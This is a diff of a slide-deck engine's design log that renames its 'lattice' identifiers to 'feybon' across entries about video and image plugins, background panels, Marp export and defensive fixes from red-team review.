-  - **Marker: `data-lattice-media`, as §4.4 decided,** not `data-lattice-figure` as the continuation brief for this slice wrote. The brief's
-    rule 3 (a browser half touches only its own figure) holds either way; the note's reason (author markup can forge `data-lattice-figure`
+  - **Marker: `data-feybon-media`, as §4.4 decided,** not `data-feybon-figure` as the continuation brief for this slice wrote. The brief's
+    rule 3 (a browser half touches only its own figure) holds either way; the note's reason (author markup can forge `data-feybon-figure`
     and the diagram rules match it with no value check) still stands.
   - **Deviation, for the owner: no `>` sigil yet.** Decision 3 gives video `>`. Widening Segno's TAGS touches the hand-tuned char-code fast
     path in `notation.ts` and a published library, and needs the proof that no deck reads an inline code span starting with `>`. This slice
@@ -1013,15 +1013,15 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   - **The note's own example does not parse.** `@video{https://youtu.be/dQw4w9WgXcQ?t=90, …}` fails in Segno: `=` ends a bare value. The
     address is quoted in every example here, and Segno's diagnostic offers the fix. Worth a line in §4.7.
   - **Migration.** `lib/core/video-migrate.js` (shared by `lint:deck --fix`'s `video-bullet` and the sweep of the five shipped decks).
-    Rendered before and after, the five decks are byte-identical once the new `data-lattice-*` attributes are dropped from both sides.
+    Rendered before and after, the five decks are byte-identical once the new `data-feybon-*` attributes are dropped from both sides.
   - **Not built in this slice:** the `file` provider row, the poster chain's later links, `description` narration, the Studio overlay for a
     `<video>`, oEmbed title offers, and the demo deck for the new syntax (the migrated `examples/video.md` is the demo until it is).
-- 2026-10-22: the trio on slice 2 (red team, inversion, checker) found no way to make Lattice build an address from a plugin's text.
+- 2026-10-22: the trio on slice 2 (red team, inversion, checker) found no way to make Feybon build an address from a plugin's text.
   It found these, fixed in the same PR: a zip plugin could claim `@video` (`shippedKinds` now includes named-only kinds); the autofix took the
   whole bullet line as the address, joined the record to a paragraph above it, and could not apply across lines (it now takes the URL token,
   puts the record in a paragraph of its own, and offers a one-line fix only); three bullet shapes that drew a clip before got no finding (any
   `video` slide with no record is now a `video-bullet` error); `aria-label` hid the visible "Watch on" words (removed, which is what made the
-  five decks identical to `main` apart from `data-lattice-*`); a list-item record left an empty list; Export-to-Marp printed the record as code
+  five decks identical to `main` apart from `data-feybon-*`); a list-item record left an empty list; Export-to-Marp printed the record as code
   (the bundle now rewrites a lone record to a plain Markdown link, `lib/plugins/video/shared/video-marp-export.js`; no poster, recorded in
   `marp-fidelity.js`); `video-not-alone` disagreed with the renderer in both directions (that fix was incomplete; see the next entry).
   **Still open:** `@video` on a slide that is not a `video` slide draws an unstyled figure (all the CSS is scoped to `section.video`); an
@@ -1054,7 +1054,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   prose-projection, the runtime's data probe) and 11 that build no address from slide text. The adversarial trio found
   one hole the masks cannot see: a plugin fence in a bullet whose output held a bare `<li>` was moved by the browser's
   parser out of the plugin's root into the author's list, and the live runtime's `qr` pass encoded it. The door now
-  refuses an orphan `<li>`/`<dd>`/`<dt>` (`doorFinishFence`), and the spec names it as the rule's second leg. The readers mask `[data-lattice-plugin]` through `maskPluginSubtrees`, so
+  refuses an orphan `<li>`/`<dd>`/`<dt>` (`doorFinishFence`), and the spec names it as the rule's second leg. The readers mask `[data-feybon-plugin]` through `maskPluginSubtrees`, so
   `rebuilt-classes.js` and the door's shadow are deleted and a plugin draws on every slide. The rule moved into
   `spec/LPM.md` §10; §4.5 above now points there. The video row this note expected to delete never existed: `video`
   was already masked-by-design (§4.5 rule 3) when the gate landed, and it is sanctioned with guard `masks` because
@@ -1067,10 +1067,10 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   prototype with the §4.9 fixes; tones and finishes are blend layers, not filters, so a background poster and an `<img>` share
   one rule and a vector PDF keeps them. Hosts declare what they decide in a manifest field, `media`, which generates both the
   parse-time table and each host guide's "Media inside" section (§7's recommendation). **The `image` plugin:** named-only,
-  `address` and `block`; an `image` slide seats a record as the same `.lattice-bg` panel `![bg](x)` made (`mirror` for the left),
+  `address` and `block`; an `image` slide seats a record as the same `.feybon-bg` panel `![bg](x)` made (`mirror` for the left),
   the new `bleed` class makes it a slide's background, a collage packs it as a tile, anywhere else it is a flow figure. The
   alias, `![title](src "description")`, still renders as an `<img>`: its alt is its title and its Markdown title its
-  description, so it carries no `data-lattice-*` stamp. **Census of the registry passes (§4.2):** none is deleted.
+  description, so it carries no `data-feybon-*` stamp. **Census of the registry passes (§4.2):** none is deleted.
   `image-adaptive` measures a picture the author named (no text-to-address path), `image-scrim` draws by class, `collage` lays
   out tiles (a record's `<img>` carries its title as alt, so the collage needs no change), and `logo-marks` re-emits an
   address already on the page with its plugin mask; the slide-text address gate passed with no new entry, and two entries
@@ -1097,7 +1097,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   a figure, and `aria-describedby` for a flow figure's description.
 - 2026-11-10: the five slice-3 guards the trio found unbuilt, built in the same PR. **The box before the bytes:** the render takes
   an optional `imageSize(url)` from its host (the CLI reads the file header, lib/core/image-dimensions.js), the image record
-  stamps `--lat-media-ar` and the `<img>`'s `width`/`height`, and the shared layer sizes the frame from the aspect; measured,
+  stamps `--fey-media-ar` and the `<img>`'s `width`/`height`, and the shared layer sizes the frame from the aspect; measured,
   the figure and the paragraph under it do not move when the picture is taken away. Every other host knows it too: the engine
   carries the size of every `sample:` picture (lib/integrations/markdown-it/sample-sizes.js, held to the files by a test), and the Studio's render
   hook answers an `asset:` photo's size from its Library record, keyed by the name the author wrote, so the preview's `blob:` URL
@@ -1113,7 +1113,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   clipped their caption at `laptop` and `huddle`, two causes of this PR's own making. The aside's cap selector grew
   (`.video-embed > .video-aside`) and outranked the tall override that lifts it, so the caption squeezed into 13rem; the
   override now has the same shape. And the shared frame kept a full 16:9 box at the column's width where the old poster had
-  shrunk to fit, so the stack ran 36px past the stage; the layer gains `--lat-media-give` (a host lets a clip's frame and poster
+  shrunk to fit, so the stack ran 36px past the stage; the layer gains `--fey-media-give` (a host lets a clip's frame and poster
   get shorter, the still cropping to cover) and the stacked `video` slide sets it on its figure, never reaching into the parts.
   The full `--strict` ratchet passes with no new or stale row; the wide demo decks render pixel-identically before and after.
 - 2026-11-10: **Markdown's picture is the record's shortcut** (owner, option A, after slice 3). A lone `![title](src "description")`
@@ -1135,7 +1135,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   no token path, and the runtime may not read an address off the page, so the record now reaches the runtime from the
   author's Markdown: marp-cli's config engine reads it from the tokens into one data block (`video-marp-engine.js`, written
   into the kit's and the bundle's `marp.config.cjs`), and the VS Code preview reads the saved deck file (`drawnRecords`).
-  The runtime draws a lone span only when its exact text is one of those records, outside `[data-lattice-plugin]`, no more
+  The runtime draws a lone span only when its exact text is one of those records, outside `[data-feybon-plugin]`, no more
   often than the Markdown holds it, and builds the figure from the record (`video-marp-dom.js`, reached through the plugin's
   `services`); the `video` layout's composer builds the card. Paired by identity rather than line, because VS Code's
   `data-line` follows the unsaved buffer: an edit above a video would otherwise have turned it back into code until a
@@ -1165,23 +1165,23 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   earlier slide, nor a `split: headings` boundary (they read one `---` slide): five cases skipped by name, recorded in
   followups.d/3126-p3-studio-carried-class.md.
 - 2026-11-11: **the `image` slide lifts only its own panels** (followups.d/3126-p1, now deleted). `wrapImageText`
-  (lib/core/bg-image.js) collected every `<div class="lattice-bg…` with a regex and moved it to section level, so an author's raw
+  (lib/core/bg-image.js) collected every `<div class="feybon-bg…` with a regex and moved it to section level, so an author's raw
   panel in a quote drew as the slide's photo and hid the real one (measured on a CLI PNG render: before, the quoted square photo
   filled the panel slot and the slide's `![bg right]` never showed). **The panel is the slide's by provenance, not by position.**
   The engine hoists a `![bg]` that sits anywhere but its own top-level paragraph (a heading, a list item, a quote, a table cell,
   prose, a lazy continuation after a list) to its own block before the slide-level block that held it
   (lib/engine/background-image.js `liftToPanels`). `slidePanelSpans` reads the section with the shared tag scanner
-  (`@laticent/markup` `scanTags`) and lifts a panel at section level, or the image plugin's panel (`data-lattice-media="image"`,
+  (`@laticent/markup` `scanTags`) and lifts a panel at section level, or the image plugin's panel (`data-feybon-media="image"`,
   a host marker author-markup.js renames) from any depth outside a plugin's drawing, so a record alone in a quote stays the photo;
   panels come out by position. The DOM mirror already moved only direct children, and image-adaptive now measures only the
   section's own panel. A first cut lifted "section level or a paragraph" and lost the photo in every other shape; the checker
   caught it with the CLI (a photo typed on the line after a list drew no photo), and each shape is now a test row. The `image`
-  layout's thirteen `.lattice-bg` rules now use the child combinator (`section.image > .lattice-bg`, no change in specificity), so
+  layout's thirteen `.feybon-bg` rules now use the child combinator (`section.image > .feybon-bg`, no change in specificity), so
   a panel left in a quote is not positioned as the slide's photo either. test/unit/core/image-text-nested-panels.test.js renders each shape
   through the real engine and the DOM mirror, one test per shape; `npm run identity:check`: 466 decks, 0 differ.
   **The Reading view, decided:** a quoted raw panel now reaches the article as the author's quoted HTML, as any quoted raw HTML
   does on a `content` slide (on `main` too); the `image` slide used to drop it only because the lift pulled it out of the quote.
-  The guarantee that matters holds: it is never re-hosted as the article's photo, and the forged `data-lattice-media` marker
+  The guarantee that matters holds: it is never re-hosted as the article's photo, and the forged `data-feybon-media` marker
   never survives (author-markup.js renames it). test/unit/transformers/prose-projection.test.js asserts exactly that now.
 - 2026-11-11: **Marp bundles draw full-bleed backgrounds again** (found by the owner in the #3132 sign-off PDFs: the `bleed` slide
   was blank in every bundle, main included). Marp renders a slide with an advanced background as three sections sharing its
@@ -1196,7 +1196,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   backing). Light ink is the palette's `dark` mode on that slide and dark ink its `light` mode, so every token follows the palette;
   a slide whose own `_class` (`data-class`) names a mode keeps it. Three hosts read the pixels, because no single place can: the
   runtime (lib/transformers/bleed-ink.js) in the Studio, the Playground and the fluid viewer; the CLI (lib/export/bleed-ink-stamp.js
-  from lattice.js, before the page loads, since its export page carries no runtime: the file is read through the deck's confiner
+  from feybon.js, before the page loads, since its export page carries no runtime: the file is read through the deck's confiner
   and drawn as a `data:` image so its pixels are readable); and Export-to-Marp (lib/export/marp-bleed-ink.js, called by both
   producers: tools/export-marp.js samples in a child Chromium, tools/bleed-ink-sampler.cjs, and the Studio in a canvas), because
   a bundle opened over `file://` may not read its local pictures' pixels (measured: the runtime pass works in a bundle only with
@@ -1223,7 +1223,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   read deck classes from Marp's front matter only, where a bundle keeps none (its `class:` and `color-mode:` move into the
   settings block), so a `print` bundle still took an ink. It read a `_class` or a `![bg]` inside a code fence. It turned a
   multi-key comment's `_class` line into a value that swallowed `_paginate`, and it skipped a comment written right after
-  another. Now the rewrite reads the deck as Lattice reads a bundle (the block folded), skips code (markdown-it's fences), edits
+  another. Now the rewrite reads the deck as Feybon reads a bundle (the block folded), skips code (markdown-it's fences), edits
   only the `_class` line of a multi-key comment, inserts below the block, and applies `classesWithInk` everywhere, so the eviction
   holds there too. `statement` left the centered list: it is a bucket, not a layout.
 - 2026-11-13: **owner, 2026-11-09: the image plugin, the video catch-up and the end of Marp's alt-text keywords all ship
@@ -1264,7 +1264,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   every `![bg]` and offer the fix. `lint:deck:all --strict`: 519 decks, no warning. Same-machine renders: the image and imagery
   galleries pixel-identical; the baseline gallery differs on one slide, whose sentence about `![bg left]` now names `mirror`.
 - 2026-11-13: **the engine break** (followups.d/3126-p2 step 3, now deleted; owner's order: no compatibility period). The
-  `lattice_background_image` ruler is gone (lib/engine/background-image.js keeps only the `sample:`/`asset:` resolver): a
+  `feybon_background_image` ruler is gone (lib/engine/background-image.js keeps only the `sample:`/`asset:` resolver): a
   `![bg …]` is an ordinary `<img>` wherever it stands, never a panel, never the section background. One deliberate read stays:
   the placed-picture kernel's rule 5 still declines to place a lone picture on a slide that holds a `![bg]` line, so an unswept
   deck's logo does not take the photo panel; the lint names the line and its fix. Retired with it: `bg-side-unread` and
@@ -1288,7 +1288,7 @@ Slices 2 and 3 do not start until #2725's check is on `main`, because they delet
   inline-media test gains a `backgroundImage` slide so the `--background-image` string it guards is in the output again, and
   the style-injection test says it now holds one writer. The Studio's photo-size prefetch read `![bg]` lines only; it asks the
   placement rule per slide. The chat's authoring rules and the `image` skeleton no longer prime `![bg]`. Stale comments and docs
-  corrected (Compose's image panel and node view, collage, marp-independence, bg-image-lift, lattice.js, bleed-ink).
+  corrected (Compose's image panel and node view, collage, marp-independence, bg-image-lift, feybon.js, bleed-ink).
   The checker then found the integration and Studio e2e decks still written in `![bg]` (player-size, slide-planes,
   frame-chrome-out-of-flow, pagination-one-mark, cli-camera-isolation, confine-cli, export-formats; photo-contrast-coach,
   compose-image, webpage-export, preview-photo-copies, library-images-render, image-card-register, export-photo-size,
